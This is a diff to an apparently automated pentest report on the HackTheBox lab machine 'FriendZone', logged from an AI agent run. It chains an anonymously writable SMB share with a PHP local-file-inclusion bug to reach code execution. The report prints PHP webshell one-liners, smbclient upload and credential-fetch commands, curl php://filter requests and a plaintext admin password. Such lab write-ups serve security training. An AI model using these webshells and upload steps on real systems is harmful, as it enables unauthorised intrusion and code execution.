@@ -9,6 +9,62 @@
 
 ## Captured
 
-Blobs for this box live under `data/llm-blobs/` for the run active at the
-time; see the collector's `/api/health` run id. Placeholder: filled by the
-report step once the run is joined.
+- Collector LLM run `20261126T024001Z-8b01caa6` — 147 blobs referencing `10.129.138.145`.
+- ArTeX task `143`; local task DB status `created`; collector `dropped=0` recorded for the run.
+- Findings:
+
+  - **high** — Anonymous writable SMB 'Development' share (world-writable /etc/Development) + dashboard.php LFI yields remote code execution as www-data; user.txt read (finding #292, `rce`)
+  - **high** — Authenticated LFI in dashboard.php?pagename= leading to RCE as www-data (via writable SMB Development share) (finding #293, `lfi`)
+
+## Evidence-backed expansion
+
+### Enumeration
+
+- Assets: host 10.129.138.145; SMB service (TCP/445); HTTPS vhost administrator1.friendzone.red (TCP/443, custom --resolve to the target). (finding #292)
+- Interfaces / parameters: (finding #292)
+- SMB shares //10.129.138.145/Development (guest write) and //10.129.138.145/general (guest read; creds.txt). (finding #292)
+- POST /login.php (username, password) and GET /dashboard.php (image_id, pagename, plus arbitrary injected GET params such as c). (finding #292)
+- Underlying flaw locations: /etc/Development at drwxrwxrwx root:root; dashboard.php include($_GET['pagename'].'.php'). (finding #292)
+- Credentials exposed via SMB: admin:<redacted> (in general/creds.txt). (finding #292)
+- Asset: 10.129.138.145 (HTB "FriendZone", Linux, Apache/2.4.29 Ubuntu, PHP app at /var/www/admin). (finding #293)
+- Interface: GET https://administrator1.friendzone.red/dashboard.php — parameter pagename (routed through include($_GET["pagename"]."\.php")). (finding #293)
+- Precondition: cookie FriendZoneAuth=<hex omitted>. This value is a hard-coded static secret, not a per-session token — login.php sets it for anyone who posts admin / WORKWORKHhallelujah@#, and dashboard.php compares against the same literal. The admin password is also … (finding #293)
+- Writable backing store used for code drop: SMB share Development (share listing comment "FriendZone Samba Server Files"; SMB path used by the LFI: /etc/Development), writable by an SMB-authenticated user; #292 also demonstrates anonymous write. (finding #293)
+
+### Attack path
+
+Listed by local ARTEX finding id; each recorded finding supplies its own enumeration scope, path, and reproduction detail.
+
+**Finding #292 (high, `rce`) — Anonymous writable SMB 'Development' share (world-writable /etc/Development) + dashboard.php LFI yields remote code execution as www-data; user.txt read**
+- **Attack path:** On the HackTheBox host friendzone (10.129.138.145), the Samba share Development (mapped to the world-writable directory /etc/Development, mode drwxrwxrwx) accepts anonymous (guest) writes, and the authenticated dashboard.php on the administrator1.friendzone.red vhost includes a caller-supplied pagename via PHP include. Chaining the two — upload a PHP webshell through SMB, then have dashboard.php include it — yields remote code execution as www-data. The admin credentials needed for the dashboard are themselves stored in the anonymous-readable general share, so the full chain is unauthenticated to RCE.
+- **Reproduction / commands:** (1) Confirm anonymous SMB write on the Development share: smbmap -H 10.129.138.145 -u guest -p '' # => Development READ, WRITE (FriendZone Samba Server Files) (2) Fetch the leaked admin credentials from the anonymous-readable general share: smbclient //10.129.138.145/general -U 'guest%' -m SMB3 -c 'get creds.txt' # creds for the admin THING: # admin:<redacted> (3) Create a PHP webshell and upload it to the writable share: printf '<?php echo "PWN:"; system($_GET["c"]); ?>' > shell.php smbclient //10.129.138.145/Development -U 'guest%' -m SMB3 \ # putting file shell.php as \shell_1843.php (4) Log in to the dashboard (vhost resolved locally to the target): curl -sk -c cj.txt --noproxy '*' \ https://administrator1.friendzone.red/login.php # 200 "Login Done ! visit /dashboard.php", sets FriendZoneAuth cookie
+
+**Finding #293 (high, `lfi`) — Authenticated LFI in dashboard.php?pagename= leading to RCE as www-data (via writable SMB Development share)**
+- **Attack path:** dashboard.php on the administrator1.friendzone.red HTTPS vhost builds a PHP include path directly from the user-controlled GET parameter pagename (include($_GET["pagename"]."\.php");). Anyone who presents the fixed FriendZoneAuth cookie can make the server include an arbitrary path, which yields (a) disclosure of arbitrary .php-suffixed files through the php://filter wrapper and (b) execution of attacker-supplied PHP dropped into the writable SMB Development share, which is the same directory (/etc/Development) on the host.
+- **Reproduction / commands:** (1) Map the vhost and get the static cookie (either by logging in, or simply reuse the value): curl --noproxy '*' -k -s -i --resolve administrator1.friendzone.red:443:10.129.138.145 \ https://administrator1.friendzone.red/login.php # -> Set-Cookie: <redacted><hex omitted> (2) Confirm the include primitive and read PHP source through the wrapper (works without a separate login request): curl -sk --noproxy '*' --resolve administrator1.friendzone.red:443:10.129.138.145 \ | grep -oE '[A-Za-z0-9+/]{60,}={0,2}' | tail -1 | base64 -d (3) Write a PHP payload onto the SMB share that maps to /etc/Development: printf '<?php system($_REQUEST["c"]); ?>' > i1842cmd.php smbclient //10.129.138.145/Development -U 'admin%WORKWORKHhallelujah@#' -m SMB2 \ (4) Include and execute it through pagename (note: no .php in the parameter — the app adds it): curl -sk --noproxy '*' --resolve administrator1.friendzone.red:443:10.129.138.145 \
+
+### Privilege escalation
+
+- **Finding #292 (high) — Anonymous writable SMB 'Development' share (world-writable /etc/Development) + dashboard.php LFI yields remote code execution as www-data; user.txt …:** On the HackTheBox host friendzone (10.129.138.145), the Samba share Development (mapped to the world-writable directory /etc/Development, mode drwxrwxrwx) accepts anonymous (guest) writes, and the authenticated dashboard.php on the administrator1.friendzone.red vhost includes a caller-supplied pagename via PHP include. Chaining the two — upload a PHP webshell through SMB, then have dashboard.php include it — yields remote code execution as www-data. The admin credentials …
+- **Finding #293 (high) — Authenticated LFI in dashboard.php?pagename= leading to RCE as www-data (via writable SMB Development share):** dashboard.php on the administrator1.friendzone.red HTTPS vhost builds a PHP include path directly from the user-controlled GET parameter pagename (include($_GET["pagename"]."\.php");). Anyone who presents the fixed FriendZoneAuth cookie can make the server include an arbitrary path, which yields (a) disclosure of arbitrary .php-suffixed files through the php://filter wrapper and (b) execution of attacker-supplied PHP dropped into the writable SMB Development share, which is …
+
+### Outcome
+
+- Queue state `solved`; retired `true` (`notes/queue.json`, id 173).
+- Saved note metadata: user flag present (accepted); root flag present (accepted). Raw flag values remain in `flags.txt`.
+- Local ARTEX task DB: `tasks.id=143` has status `created`.
+- Findings recorded for this task: 2 (finding IDs #292, #293).
+- Measured impact recorded in finding reports: #292: Share permissions (measured): smbmap reports Development READ, WRITE; general READ ONLY; Files/print$/IPC$ NO ACCESS for the guest session — 1 of 4 data shares is guest-writable, and that same share is the one included by the web app. Payload execution (measured): 1 of 1 … | #293: Code execution: 1 of 1 uploaded webshell payloads (i1842cmd.php, system($_REQUEST["c"])) executed, with command output returned in the HTTP response; effective UID was uid=33(www-data) gid=33(www-data) groups=33(www-data). Arbitrary file read: 1 of 1 reader payload (i1842x.php …
+
+### Source references
+
+- Queue entry: `notes/queue.json` (id 173, slug `friendzone-173`, state `solved`, retired `true`).
+- Task record: `data/tasks/143/` (24 files; task name `HTB FriendZone (10.129.138.145)`).
+- Local ARTEX task DB findings: #292, #293.
+- Captured transcripts: `data/transcripts/conv-293.jsonl`, `data/transcripts/conv-294.jsonl`, `data/transcripts/exp143-planner.jsonl`, `data/transcripts/exp143-worker-i1838.jsonl`, `data/transcripts/exp143-worker-i1842.jsonl`, `data/transcripts/exp143-worker-i1843.jsonl`, `data/transcripts/exp143-worker-i1844.jsonl`.
+- Collector LLM blobs: run `20261126T024001Z-8b01caa6` — 147 blobs referencing `10.129.138.145`.
+- Historical ARTEX run log: `.work/logs/box-173.log` (main checkout).
+
+### Evidence gaps
+
+- The ARTEX task hit the 20-minute budget and was paused (`timeout after 20m`); flags were accepted by outer run bookkeeping rather than by ARTEX goal completion.
